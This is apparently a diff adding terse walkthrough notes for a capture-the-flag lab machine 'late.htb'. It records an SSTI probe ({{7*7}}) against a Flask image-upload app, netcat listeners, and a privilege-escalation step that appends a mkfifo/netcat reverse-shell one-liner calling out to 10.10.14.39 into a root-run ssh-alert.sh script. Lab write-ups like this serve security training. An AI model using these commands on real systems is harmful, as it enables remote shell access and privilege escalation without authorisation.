@@ -1,0 +1,17 @@
+- images.late.htb
+--> software: Flask
+
+upload: {{7*7}} as screenshot
+output: 49 --> ssti vulnerability
+
+$ sudo python3 -m http.server
+$ nc -lvnp 4554
+upload: payload.png
+
+--> ssh-keygen
+--> /usr/local/sbin/ssh-alert.sh
+late$ echo "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.14.39 4555 >/tmp/f" >> ssh-alert.sh
+
+kali$ nc -lvnp 4555
+
+kali$ ssh -i late.priv svc_acc@late.htb
